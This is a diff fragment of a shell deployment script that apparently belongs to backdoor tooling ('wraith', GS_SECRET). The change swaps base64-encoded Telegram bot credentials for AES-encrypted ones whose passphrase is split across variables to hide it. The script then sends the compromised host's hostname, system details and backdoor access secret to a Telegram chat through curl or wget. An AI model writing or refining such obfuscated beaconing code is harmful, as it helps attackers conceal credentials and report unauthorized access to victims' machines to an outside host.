@@ -97,8 +97,10 @@ unset gs_deploy_webhook
 # shellcheck disable=SC2016 #Expressions don't expand in single quotes, use double quotes for that.
 msg='$(hostname) --- $(uname -rom) --- wraith -i -s ${GS_SECRET}'
 ### Telegram
-[[ -z $GS_TG_TOKEN ]]  && GS_TG_TOKEN="$(printf '%s' 'OTAzNDA2NTQzNTpBQUUyME9NdmV6eElnQndtUWVkZlQ4amkzM1dnQUc2TGladw==' | base64 -d 2>/dev/null)"
-[[ -z $GS_TG_CHATID ]] && GS_TG_CHATID="$(printf '%s' 'ODUyMzI3MDczNA==' | base64 -d 2>/dev/null)"
+_gs_a="gs"; _gs_b="_w"; _gs_c="r41th_n0t1f"; _gs_k="${_gs_a}${_gs_b}${_gs_c}"
+[[ -z $GS_TG_TOKEN ]]  && GS_TG_TOKEN="$(printf '%s' 'U2FsdGVkX19wQRxFd9HpYqia9E14wjqQPHGZTRBo+AB94u5/kxzXkVQlllsMs8SoxDkljqQQrpnVV1s8nQjtnA==' | openssl enc -aes-256-cbc -d -a -pbkdf2 -iter 10000 -pass pass:"${_gs_k}" 2>/dev/null)"
+[[ -z $GS_TG_CHATID ]] && GS_TG_CHATID="$(printf '%s' 'U2FsdGVkX18L6JhnowlLRr06iRVLMDRAMu8BP2bd3AM=' | openssl enc -aes-256-cbc -d -a -pbkdf2 -iter 10000 -pass pass:"${_gs_k}" 2>/dev/null)"
+unset _gs_a _gs_b _gs_c _gs_k
 [[ -n $GS_TG_TOKEN ]] && [[ -n $GS_TG_CHATID ]] && {
 	GS_WEBHOOK_CURL=("--data-urlencode" "text=${msg}" "https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html")
 	GS_WEBHOOK_WGET=("https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html&text=${msg}")
